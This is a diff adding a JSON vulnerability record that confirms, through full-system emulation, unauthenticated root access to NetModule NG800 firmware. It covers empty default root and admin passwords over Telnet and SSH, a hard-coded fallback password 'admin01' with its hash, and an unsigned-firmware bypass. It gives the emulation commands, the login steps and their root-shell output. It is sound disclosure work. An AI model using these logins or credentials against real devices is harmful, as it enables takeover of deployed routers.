@@ -1,0 +1,29 @@
+{
+  "id": "B16-22",
+  "vendor": "NetModule",
+  "product": "NG800",
+  "title": "NetModule NG800 (NETBIRD 5.0.0.104) — factory-default root/admin accounts with an empty password, Telnet and SSH (dropbear -B) enabled and firewall off: unauthenticated root over the network, which enables the updateSoftware -f unsigned-firmware bypass",
+  "cwe": "CWE-1392 (primary), CWE-287, CWE-798",
+  "cvss31": "9.8 CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+  "status": "confirmed",
+  "screenshots": [
+    "image/1.png",
+    "image/2.png",
+    "image/3.png",
+    "image/4_emulation.png",
+    "image/5_emulation.png"
+  ],
+  "emulation": {
+    "level": "full_system",
+    "status": "confirmed",
+    "arch": "armhf (ARM 32-bit hard-float, musl); qemu-system-arm 10.2.1 -M virt,highmem=off -cpu cortex-a15 -m 768 -accel tcg; generic Debian kernel 6.1.0-50-armmp booting the firmware's rootfs tar as initramfs with the vendor /etc/preinit, /sbin/init, rcS and init.d scripts unmodified",
+    "command": "python3 -I poc/emu/emu_login.py <work> <out> <rootfs tar (TLV tag 0x1000)> x <report_dir>/poc/telnet_blank_login.py  # boots qemu-system-arm -M virt,highmem=off -cpu cortex-a15 -m 768 -accel tcg -kernel vmlinuz-6.1.0-50-armmp -initrd boot.cpio.gz -append 'console=ttyAMA0,115200 rdinit=/init' -netdev user,restrict=on,net=192.168.0.0/24,hostfwd=tcp:127.0.0.1:<p80>-192.168.0.1:80,hostfwd=tcp:127.0.0.1:<p23>-192.168.0.1:23,hostfwd=tcp:127.0.0.1:<p22>-192.168.0.1:22; then raw Telnet to 127.0.0.1:<p23> sending only 'root'; ssh -v -p <p22> -o PubkeyAuthentication=no -o PreferredAuthentications=password,keyboard-interactive root@127.0.0.1 'id; cat /etc/release-info'; python3 -I poc/emu/emu_quick.py ... (PoC + modifyAdminAccount/admin01 probes)",
+    "observed": "Telnet :23 'root' -> 'netbird login: root' -> BusyBox v1.35.0 banner -> /root $, no password prompt; id = uid=0(admin) gid=0(root) groups=0(root), login name=root uid=0 home=/root, /etc/release-info version 5.0.0.104, /etc/shadow admin:: /root::, /etc/factory-state present, ps: 'telnetd -F -S -l /bin/login -p 23' and 'dropbear -p 22 -T 10 -B', netstat 0.0.0.0:22 :::22 :::23 LISTEN. SSH :22 with PubkeyAuthentication=no: 'Authenticated to 127.0.0.1 ([127.0.0.1]:47695) using \"none\".', uid=0, exit 0, no password prompt. Telnet 'admin' -> 'NBXXX Command Line Interface (version 1.2) ... Ready to serve.'. Serial console ttyAMA0 'root' + ENTER -> BusyBox shell prompt /root $ (follow-up id cut off by the guest's self-reboot). poc/telnet_blank_login.py run from the host: exit 0, uid=0. modifyAdminAccount run with empty admin.password/admin.hash: /etc/shadow root and admin get $5$/NuEI1rST2FYmlSd$CeXX6dYBwiMT043vCD2pWQXC4S2UhL1/yadNCV.F5.9, /etc/factory-state removed, in-guest cryptpw -m sha256 -S <salt> admin01 reproduces that hash; a new Telnet session with root / admin01 then reaches a shell with uid=0(root). GET /admin/login.php unauthenticated: 200 OK with the factory password-setup form.",
+    "screenshots": [
+      "image/4_emulation.png",
+      "image/5_emulation.png"
+    ],
+    "reason": "Not verified in emulation: flashing an unsigned image with updateSoftware -f (no eMMC/MTD in the guest, not executed), WAN-side reachability on a real network, the vendor kernel (no AM335x machine in QEMU; generic kernel lacks the firmware's netfilter modules, so the firewall-off default could not be evaluated), and the swupdate -f code path itself (static evidence only). The emulated guest reboots itself ~200 s after boot because the missing eMMC/overlay makes S280update run its update-finishing path (environment artefact)."
+  },
+  "notes": "Firmware SHA-256 re-verified (90e4faea...c511); image split into its 20 TLV members (rootfs = tag 0x1000 at 0xF23, 50,346,193-byte gzip -> 119,951,360-byte tar, 4,385 entries) and every quoted file/line re-read. Corrections to analysis_batch_16/runs/B16-22/report.md and verdict.json: (1) the -B branch is etc/init.d/dropbear:67-69 (report: 'line ~65'); (2) the -f handler of updateSoftware is at lines 112-115 (usage line 60), not line 138; (3) swupdate: getopt string d:g:n:pt:ifraFshv is at VA 0x556e0 / file offset 0x456e0 (0x14c70 is the movt that loads it), str r0,[r6,#0x400] 0x4b738, 'Forcing installation of an unsigned image.' log call 0x4b740 (string file offset 0x4b200), 'Image is not signed!' 0x4b22c and the mode check at 0x4df30-0x4dff4 were re-confirmed with llvm-objdump; the bl at 0x4dff4 targets 0x177a4 (the report names the callee finishValidation at 0x17634, not re-checked). (4) All other factory-default facts of the original report hold (etc/shadow, etc/default/dropbear, etc/default/telnetd, /etc/init.d/telnet, factory-config.cfg.gz lines 12708/13770-13774/6592, firewall.status=0). New findings: modifyAdminAccount:20-25 falls back to a hard-coded password admin01 for root and admin when no admin password is configured (CWE-798, confirmed in emulation); /etc/profile:12 ships 'alias tftpupdate=... updateSoftware -v -f -r tftp://192.168.1.254/latest'; the web first-login wizard (login.php:16-39, auth.php:176-182/485-494) protects HTTP only; dropbear -B accepts SSH 'none' authentication for the blank account. Existing emulation_evidence/ (Codex) was read and checked: consistent (ReachOK 54.5 s with the harness init; native boot to 'netbird login:' in 138 s with telnetd and 'dropbear -p 22 -T 10 -B' listening) but contains no login attempt, so the logins were done in new runs. Emulation runs: main run 2026-12-28 21:35-21:40 CST (Telnet/SSH/admin/serial), quick run 21:49-21:53 CST (PoC script, admin01 fallback). Evidence and drivers in poc/emu/; earlier partial runs of the session are described in poc/README.md (driver bugs of mine: a wrong path argument for the PoC probe and a stale-prompt readiness check in the first multi-cycle driver, both redone). 'ssh Tsinghua' is not configured on this host; the job runs on the server itself, so everything was done on the local filesystem."
+}
